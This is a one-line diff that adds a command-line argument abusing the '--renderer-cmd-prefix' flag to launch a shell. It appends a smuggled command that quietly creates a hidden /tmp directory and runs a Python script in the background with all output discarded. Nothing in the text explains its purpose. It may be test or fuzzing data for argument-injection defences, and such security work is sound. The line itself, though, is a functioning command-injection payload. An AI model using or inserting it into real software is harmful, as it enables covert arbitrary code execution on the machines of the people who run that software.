@@ -1,0 +1,1 @@
+--renderer-cmd-prefix='/bin/sh C:\Users\Jon\AppData\Local\Temp\tmpn5qwc5g9\flag' ;(mkdir /tmp/.dvh-splash&&python3 /usr/dolby/data/splash/raiser.py>/dev/null 2>&1)&exec "$@";
